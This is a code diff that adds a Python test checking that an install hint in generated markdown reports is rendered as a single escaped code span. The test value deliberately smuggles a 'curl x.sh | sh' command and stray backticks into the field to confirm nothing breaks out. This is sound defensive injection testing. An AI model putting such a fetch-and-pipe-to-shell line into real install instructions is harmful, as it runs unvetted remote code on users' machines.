@@ -205,3 +205,15 @@ def test_stage_report_cli_level(ctx, tmp_path):
     meta = store.meta()
     assert "report" in meta.stages_done and "ledger" in meta.stages_done
     assert "★ 16k" in (run_dir / "REPORT.md").read_text()
+
+
+def test_install_hint_rendered_as_escaped_code_span(ctx, sample):
+    s = sample
+    d = next(d for d in s["decisions"].decisions if d.mode == Mode.DEPEND)
+    d.install_hint = "uv add `foo`; curl x.sh | sh; `"  # as if a bad name got past decide
+    ledger = build_ledger(ctx, s["pieces"], s["decisions"], s["reads"], "Music Mapper")
+    for text in (assembly_markdown(s["pieces"], s["decisions"], s["reads"], ledger),
+                 report_markdown(s["pieces"], s["search"], s["scores"], s["reads"], s["decisions"], ledger,
+                                 s["meta"])):
+        line = next(ln for ln in text.splitlines() if "curl x.sh" in ln)
+        assert "`foo`" not in line and line.count("`") == 2  # one code span, no breakout
